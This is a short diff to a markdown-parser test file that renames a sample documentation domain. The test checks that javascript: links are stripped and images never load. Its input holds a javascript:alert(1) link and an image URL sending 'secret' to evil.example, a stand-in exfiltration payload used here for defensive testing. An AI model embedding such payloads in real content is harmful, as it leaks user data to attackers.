@@ -66,7 +66,7 @@ test("HTML the model echoes from content stays visible text", () => {
 
 test("only http(s) and mailto become links, and images never load", () => {
   const [paragraph] = parseMarkdown(
-    "[a](javascript:alert(1)) [b](./VISUAL-EDITING.md) [c](https://tessera.dev/docs) [d](mailto:x@y.z) ![leak](https://evil.example/?d=secret)",
+    "[a](javascript:alert(1)) [b](./VISUAL-EDITING.md) [c](https://zelto.dev/docs) [d](mailto:x@y.z) ![leak](https://evil.example/?d=secret)",
   );
   expect(paragraph).toEqual({
     kind: "paragraph",
@@ -75,7 +75,7 @@ test("only http(s) and mailto become links, and images never load", () => {
       { kind: "text", text: " " },
       { kind: "text", text: "b" },
       { kind: "text", text: " " },
-      { kind: "link", href: "https://tessera.dev/docs", children: [{ kind: "text", text: "c" }] },
+      { kind: "link", href: "https://zelto.dev/docs", children: [{ kind: "text", text: "c" }] },
       { kind: "text", text: " " },
       { kind: "link", href: "mailto:x@y.z", children: [{ kind: "text", text: "d" }] },
       { kind: "text", text: " " },
